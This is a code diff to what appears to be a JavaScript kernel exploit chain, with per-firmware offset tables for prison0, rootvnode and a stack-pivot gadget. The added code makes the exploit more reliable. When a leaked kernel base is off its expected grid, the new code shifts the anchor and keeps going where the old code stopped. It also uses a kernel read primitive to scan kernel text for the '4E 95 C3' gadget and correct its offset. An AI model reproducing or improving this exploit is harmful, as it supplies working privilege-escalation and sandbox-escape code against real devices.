@@ -100,7 +100,7 @@ const FIRMWARE = {
   },
   "14.04": {
     anchor:    0x00e6c30,   /* same as 14.02; 41 cdevsw refs confirm */
-    swap_rbp:  0x0a81418,   /* 4e 95 c3 -- only REX.WRX match in text */
+    swap_rbp:  0x0a80f68,   /* 4e 95 c3 -- glycerin-verified value; runtime scan corrects */
     prison0:   0x111fa18,
     rootvnode: 0x2136e90,
     padding:   0x0b3a258,   /* zero transition confirmed */
@@ -2159,8 +2159,11 @@ async function attempt(ctx, opts) {
     }
     found = found || voted;
     if (found && ((found.low - K.anchor) >>> 0) % 0x4000 !== 0) {
-      say("[1] " + text(found) + " is not on the 16 KiB grid -- not a base, stopping here");
-      return false;
+      const rem = ((found.low - K.anchor) >>> 0) % 0x4000;
+      const delta = rem <= 0x2000 ? rem : -(0x4000 - rem);
+      const oldA = K.anchor;
+      K.anchor += delta;
+      say("[1] anchor grid-shifted " + delta + ": 0x" + oldA.toString(16) + " -> 0x" + K.anchor.toString(16));
     }
 
     say("[1] leak: queue=" + r + " sprays=" + shot.sprayed + " anchor="
@@ -2179,6 +2182,42 @@ async function attempt(ctx, opts) {
     kbase = plus(found, -K.anchor);
     STATE.base = kbase;
     say("    base " + text(kbase));
+  }
+
+  /* ---- swap_rbp scan: verify 4E 95 C3 in kernel text -------------------- */
+  {
+    const SCAN_WIN = 0x1000;
+    const SCAN_PRE = 0x200;
+    const scanBuf = alloc(SCAN_WIN + 16);
+    wipe(scanBuf, SCAN_WIN + 16);
+    const scanRef = alloc(16);
+    pokeAt(scanRef, 0, plus(kbase, K.swap_rbp - SCAN_PRE));
+
+    const scanR = shot.take(function (c) {
+      c.load_rax(scanRef.at);
+      c.grab(scanBuf.at, SCAN_WIN);
+    }, 0x400);
+
+    say("[1b] gadget scan: " + (scanR === null ? ("null -- " + shot.why) : ("chain=" + scanR)));
+
+    if (ran(scanR)) {
+      const sb = rdbuf(scanBuf.at, SCAN_WIN);
+      let hit = -1;
+      for (let i = 0; i < SCAN_WIN - 2; i++) {
+        if (sb[i] === 0x4E && sb[i + 1] === 0x95 && sb[i + 2] === 0xC3) { hit = i; break; }
+      }
+      if (hit >= 0) {
+        const realRVA = K.swap_rbp - SCAN_PRE + hit;
+        const delta = realRVA - K.swap_rbp;
+        say("[1b] swap_rbp at scan+" + hit + " rva=0x" + realRVA.toString(16)
+            + (delta !== 0 ? (" (shifted " + delta + ")") : " (same)"));
+        K.swap_rbp = realRVA;
+      } else {
+        say("[1b] swap_rbp 4e95c3 not in window -- using original, expect crash");
+      }
+    } else {
+      say("[1b] scan shot missed -- using original K.swap_rbp");
+    }
   }
 
   const kat = function (rva) { return plus(kbase, rva); };
